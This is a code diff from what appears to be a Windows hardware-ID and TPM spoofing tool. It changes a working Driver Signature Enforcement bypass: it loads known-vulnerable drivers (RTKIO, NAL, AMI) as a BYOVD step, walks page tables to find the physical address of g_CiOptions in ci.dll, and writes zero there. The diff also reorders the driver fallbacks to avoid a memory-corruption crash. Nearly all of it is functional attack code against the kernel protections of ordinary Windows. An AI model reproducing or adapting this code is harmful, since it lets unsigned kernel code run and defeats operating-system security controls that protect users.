@@ -1583,12 +1583,17 @@ static ULONG_PTR FindDTB(void)
             return commonDTBs[i];
         }
     }
-    LogInfo(L"DTB: common addresses failed (%lu tested), scanning physical memory...", tested);
+    LogInfo(L"DTB: common addresses failed (%lu tested)", tested);
+
+    /* RTKIO: each MAP corrupts a PFN entry (no safe unmap). Limit to Strategy 1 only. */
+    if (g_VulnType == VULN_RTKIO) {
+        LogFail(L"DTB: RTKIO driver — skipping extended scan (PFN_LIST_CORRUPT risk)");
+        return 0;
+    }
+    LogInfo(L"DTB: scanning physical memory (safe driver: MAP+UNMAP)...");
 
     /* Strategy 2: scan physical memory via PhysRead — read each 4KB page into local buffer,
-       scan for EPROCESS DTB-like values at offset 0x28 from every 8-byte boundary.
-       PhysRead uses 4KB MAP per new page (the only size RTKIO supports for RAM).
-       Scan in stages to limit leaked kernel VA (~4KB per MAP, never unmapped). */
+       scan for EPROCESS DTB-like values at offset 0x28 from every 8-byte boundary. */
     static const struct { ULONG_PTR start; ULONG_PTR end; } stages[] = {
         { 0x100000,  0x400000  },  /* 1MB-4MB: System EPROCESS usually here */
         { 0x400000,  0x1000000 },  /* 4MB-16MB */
@@ -1748,98 +1753,91 @@ static ULONG_PTR g_CiOptionsPA=0;
 static ULONG g_CiOptionsOrig=0;
 static BOOLEAN g_DsePatched=FALSE;
 
-/* ===== Direct Physical DSE Bypass — no DTB needed ===== */
-
-static ULONG_PTR FindPEPhysical(ULONG targetSize, LPCWSTR name)
-{
-    LogInfo(L"FindPEPhys: scanning for %s (SizeOfImage=%u)...", name, targetSize);
-    ULONG checked = 0;
-    for (ULONG_PTR addr = 0x200000; addr < 0x20000000ULL; addr += 0x200000) {
-        USHORT mz = 0;
-        if (!PhysRead(addr, &mz, 2) || mz != 0x5A4D) continue;
-        LONG lfanew = 0;
-        if (!PhysRead(addr + 0x3C, &lfanew, 4)) continue;
-        if (lfanew < 0 || lfanew > 0x1000) continue;
-        ULONG sig = 0;
-        if (!PhysRead(addr + lfanew, &sig, 4) || sig != 0x4550) continue;
-        ULONG soi = 0;
-        if (!PhysRead(addr + lfanew + 0x50, &soi, 4)) continue;
-        checked++;
-        if (soi == targetSize) {
-            LogOk(L"FindPEPhys: %s at PA=%llX (checked %lu PEs)", name, (ULONG64)addr, checked);
-            return addr;
-        }
-    }
-    LogFail(L"FindPEPhys: %s not found (checked %lu PEs in 2MB-512MB)", name, checked);
-    return 0;
-}
+/* ===== DSE Bypass via DTB + page-table walk ===== */
 
 static BOOL DirectDSEBypass(void)
 {
     if (!g_CiBase || !g_CiSize) { LogFail(L"DirectDSE: no CiBase/CiSize"); return FALSE; }
 
-    /* Step 1: find ci.dll in physical memory (large pages → 2MB-aligned, contiguous) */
-    ULONG_PTR ciPhys = FindPEPhysical(g_CiSize, L"ci.dll");
-    if (!ciPhys) {
-        LogFail(L"DirectDSE: ci.dll not found physically (may not use large pages)");
-        return FALSE;
-    }
-
-    /* Step 2: load ci.dll locally to find CiInitialize RVA + g_CiOptions RVA */
+    /* Step 1: find g_CiOptions RVA from LOCAL ci.dll (zero PhysRead calls) */
     HMODULE hCi = LoadLibraryExW(L"ci.dll", NULL, DONT_RESOLVE_DLL_REFERENCES);
     if (!hCi) { LogFail(L"DirectDSE: LoadLibrary ci.dll failed"); return FALSE; }
     ULONG_PTR ciLocal = (ULONG_PTR)hCi;
     ULONG_PTR ciInit = (ULONG_PTR)GetProcAddress(hCi, "CiInitialize");
-    if (!ciInit) { LogFail(L"DirectDSE: CiInitialize export not found"); FreeLibrary(hCi); return FALSE; }
+    if (!ciInit) { LogFail(L"DirectDSE: CiInitialize not found"); FreeLibrary(hCi); return FALSE; }
 
     ULONG_PTR ciInitRVA = ciInit - ciLocal;
     LogInfo(L"DirectDSE: CiInitialize RVA=0x%llX", (ULONG64)ciInitRVA);
 
-    /* Step 3: scan CiInitialize for mov [rip+disp] pattern → g_CiOptions RVA */
-    ULONG_PTR ciOptionsRVA = 0;
-    for (ULONG off = 0; off < 0x1000; off++) {
+    ULONG_PTR candidateRVAs[16];
+    int nCand = 0;
+    for (ULONG off = 0; off < 0x1000 && nCand < 16; off++) {
         PUCHAR p = (PUCHAR)ciInit + off;
-        INT32 disp; int instrLen = 0, dispOff, nextLen;
+        INT32 disp = 0; int dispOff = 0, nextLen = 0;
 
         if ((p[0]==0x89&&p[1]==0x0D)||(p[0]==0x89&&p[1]==0x05))
-            { instrLen = 6; dispOff = 2; nextLen = 6; }
+            { dispOff = 2; nextLen = 6; }
         else if (p[0]==0x44&&((p[1]==0x89&&p[2]==0x05)||(p[1]==0x89&&p[2]==0x0D)))
-            { instrLen = 7; dispOff = 3; nextLen = 7; }
+            { dispOff = 3; nextLen = 7; }
         else if (p[0]==0xC7&&p[1]==0x05)
-            { instrLen = 10; dispOff = 2; nextLen = 10; }
+            { dispOff = 2; nextLen = 10; }
         else continue;
 
         disp = *(INT32*)(p + dispOff);
-        ULONG_PTR tLocal = (ULONG_PTR)(p + nextLen) + disp;
-        ULONG_PTR tRVA = tLocal - ciLocal;
-
-        /* Verify: read from physical ci.dll at this RVA */
-        ULONG val = 0;
-        if (!PhysRead(ciPhys + tRVA, &val, 4)) continue;
-        if (val==0x6||val==0x26||val==0x0E||val==0x1E||val==0x8||val==0x28) {
-            ciOptionsRVA = tRVA;
-            g_CiOptionsOrig = val;
-            LogOk(L"DirectDSE: g_CiOptions RVA=0x%llX PA=%llX val=0x%X",
-                (ULONG64)tRVA, (ULONG64)(ciPhys+tRVA), val);
-            break;
+        ULONG_PTR tRVA = (ULONG_PTR)(p + nextLen) + disp - ciLocal;
+        if (tRVA < g_CiSize) {
+            BOOL dup = FALSE;
+            for (int j = 0; j < nCand; j++) if (candidateRVAs[j] == tRVA) { dup = TRUE; break; }
+            if (!dup) candidateRVAs[nCand++] = tRVA;
         }
     }
     FreeLibrary(hCi);
-    if (!ciOptionsRVA) { LogFail(L"DirectDSE: g_CiOptions pattern not found"); return FALSE; }
+    LogInfo(L"DirectDSE: %d candidate g_CiOptions RVAs from CiInitialize", nCand);
+    if (!nCand) { LogFail(L"DirectDSE: no candidate RVAs"); return FALSE; }
 
-    /* Step 4: patch g_CiOptions to 0 via physical write */
-    g_CiOptionsPA = ciPhys + ciOptionsRVA;
-    g_CiOptionsVA = g_CiBase + ciOptionsRVA;
+    /* Step 2: find DTB (CR3) via page-table scanning
+       NAL/AMI: safe MAP+UNMAP, can scan freely
+       RTKIO: limited to common DTBs only (PFN risk) */
+    BOOL safeDriver = (g_VulnType == VULN_NAL || g_VulnType == VULN_AMI);
+    LogInfo(L"DirectDSE: finding DTB (driver=%s, safe=%d)...",
+        safeDriver ? L"NAL/AMI" : L"RTKIO", safeDriver);
+    g_DTB = FindDTB();
+    if (!g_DTB) {
+        LogFail(L"DirectDSE: DTB not found");
+        if (!safeDriver) LogInfo(L"DirectDSE: RTKIO cannot safely scan — try NAL/AMI driver");
+        return FALSE;
+    }
+    LogOk(L"DirectDSE: DTB=%llX", (ULONG64)g_DTB);
+
+    /* Step 3: translate ci.dll g_CiOptions VA → PA via page tables */
+    ULONG_PTR ciOptionsRVA = 0;
+    for (int i = 0; i < nCand; i++) {
+        ULONG_PTR va = g_CiBase + candidateRVAs[i];
+        ULONG_PTR pa = V2P(va);
+        if (!pa) { LogInfo(L"DirectDSE: V2P(%llX) failed for RVA %llX", (ULONG64)va, (ULONG64)candidateRVAs[i]); continue; }
+        ULONG val = 0;
+        if (!PhysRead(pa, &val, 4)) continue;
+        if (val==0x6||val==0x26||val==0x0E||val==0x1E||val==0x8||val==0x28) {
+            ciOptionsRVA = candidateRVAs[i];
+            g_CiOptionsOrig = val;
+            g_CiOptionsPA = pa;
+            g_CiOptionsVA = va;
+            LogOk(L"DirectDSE: g_CiOptions RVA=0x%llX VA=%llX PA=%llX val=0x%X",
+                (ULONG64)ciOptionsRVA, (ULONG64)va, (ULONG64)pa, val);
+            break;
+        }
+    }
+    if (!ciOptionsRVA) { LogFail(L"DirectDSE: g_CiOptions value not found among %d candidates", nCand); return FALSE; }
+
+    /* Step 4: patch g_CiOptions to 0 */
     ULONG zero = 0;
     if (!PhysWrite(g_CiOptionsPA, &zero, 4)) { LogFail(L"DirectDSE: PhysWrite failed"); return FALSE; }
-
-    /* Verify */
     ULONG check = 0xFFFF;
     PhysRead(g_CiOptionsPA, &check, 4);
     if (check != 0) { LogFail(L"DirectDSE: verify failed (read back 0x%X)", check); return FALSE; }
 
     g_DsePatched = TRUE;
-    LogOk(L"DirectDSE: g_CiOptions patched to 0 (was 0x%X)", g_CiOptionsOrig);
+    LogOk(L"DirectDSE: g_CiOptions patched to 0 (was 0x%X) via DTB page-walk", g_CiOptionsOrig);
     return TRUE;
 }
 
@@ -2447,27 +2445,29 @@ static DWORD ThreadBootDriverInstallInner(void)
 
     LogOk(L"Drivers extracted");
 
-    /* Phase 1: BYOVD — try RTKIO → NAL → AMI (3 fallbacks) */
+    /* Phase 1: BYOVD — try NAL → AMI → RTKIO (NAL/AMI safe MAP+UNMAP for DSE scan) */
     LogInfo(L"Loading BYOVD...");
-    BOOL vulnOk = TryLoadVulnDriver(tmpDir, L"rtkiow10x64.sys",
-        RTKIO_SERVICE_NAME, RTKIO_DEVICE_NAME, VULN_RTKIO);
+    BOOL vulnOk = TryLoadVulnDriver(tmpDir, L"sawaf64e.sys",
+        NAL_SERVICE_NAME, NAL_DEVICE_NAME, VULN_NAL);
     if (!vulnOk) {
-        LogInfo(L"RTKIO failed, trying NAL...");
-        vulnOk = TryLoadVulnDriver(tmpDir, L"sawaf64e.sys",
-            NAL_SERVICE_NAME, NAL_DEVICE_NAME, VULN_NAL);
-    }
-    if (!vulnOk) {
-        LogInfo(L"NAL failed, trying AMI (SawafV1)...");
+        LogInfo(L"NAL failed, trying AMI...");
         vulnOk = TryLoadVulnDriver(tmpDir, L"SawafV1X64_1.sys",
             AMI_SERVICE_NAME, AMI_DEVICE_NAME, VULN_AMI);
+    }
+    if (!vulnOk) {
+        LogInfo(L"AMI failed, trying RTKIO (limited scan)...");
+        vulnOk = TryLoadVulnDriver(tmpDir, L"rtkiow10x64.sys",
+            RTKIO_SERVICE_NAME, RTKIO_DEVICE_NAME, VULN_RTKIO);
     }
     if (!vulnOk) { LogFail(L"BYOVD failed (all 3 drivers)"); goto cleanup_files; }
     LogOk(L"BYOVD loaded");
 
-    /* Phase 2: Direct DSE bypass (no DTB needed) */
+    /* Phase 2: DSE bypass via DTB + page-table walk */
     FindModuleBases();
     if (!g_NtBase) { LogFail(L"ntoskrnl not found"); UnloadVulnDriver(); goto cleanup_files; }
-    LogInfo(L"Direct DSE bypass (NtBase=%llX, CiBase=%llX)...", (ULONG64)g_NtBase, (ULONG64)g_CiBase);
+    LogInfo(L"DSE bypass (NtBase=%llX, CiBase=%llX, driver=%s)...",
+        (ULONG64)g_NtBase, (ULONG64)g_CiBase,
+        g_VulnType==VULN_NAL?L"NAL":g_VulnType==VULN_AMI?L"AMI":L"RTKIO");
     if (!DirectDSEBypass()) { LogFail(L"DSE bypass failed"); UnloadVulnDriver(); goto cleanup_files; }
     LogOk(L"DSE disabled (direct physical)");
 
@@ -2593,9 +2593,9 @@ static DWORD WINAPI ThreadTpmSpoof(LPVOID lpParam)
         LogInfo(L"[6/6] Drivers extracted, loading BYOVD...");
         if (drvOk) {
             struct { LPCWSTR file; LPCWSTR svc; LPCWSTR dev; VULN_DRIVER_TYPE type; LPCWSTR name; } byovd[] = {
-                { L"rtkiow10x64.sys", RTKIO_SERVICE_NAME, RTKIO_DEVICE_NAME, VULN_RTKIO, L"RTKIO" },
                 { L"sawaf64e.sys", NAL_SERVICE_NAME, NAL_DEVICE_NAME, VULN_NAL, L"NAL" },
                 { L"SawafV1X64_1.sys", AMI_SERVICE_NAME, AMI_DEVICE_NAME, VULN_AMI, L"AMI" },
+                { L"rtkiow10x64.sys", RTKIO_SERVICE_NAME, RTKIO_DEVICE_NAME, VULN_RTKIO, L"RTKIO" },
             };
             BOOL memOk = FALSE;
             for (int bi = 0; bi < 3 && !memOk; bi++) {
@@ -2708,9 +2708,9 @@ static DWORD WINAPI ThreadPermanentSpoof(LPVOID lpParam)
         LogInfo(L"[3/9] Drivers extracted, loading BYOVD...");
         if (drvOk) {
             struct { LPCWSTR file; LPCWSTR svc; LPCWSTR dev; VULN_DRIVER_TYPE type; LPCWSTR name; } bd[] = {
-                { L"rtkiow10x64.sys", RTKIO_SERVICE_NAME, RTKIO_DEVICE_NAME, VULN_RTKIO, L"RTKIO" },
                 { L"sawaf64e.sys", NAL_SERVICE_NAME, NAL_DEVICE_NAME, VULN_NAL, L"NAL" },
                 { L"SawafV1X64_1.sys", AMI_SERVICE_NAME, AMI_DEVICE_NAME, VULN_AMI, L"AMI" },
+                { L"rtkiow10x64.sys", RTKIO_SERVICE_NAME, RTKIO_DEVICE_NAME, VULN_RTKIO, L"RTKIO" },
             };
             BOOL memOk2 = FALSE;
             for (int bi = 0; bi < 3 && !memOk2; bi++) {
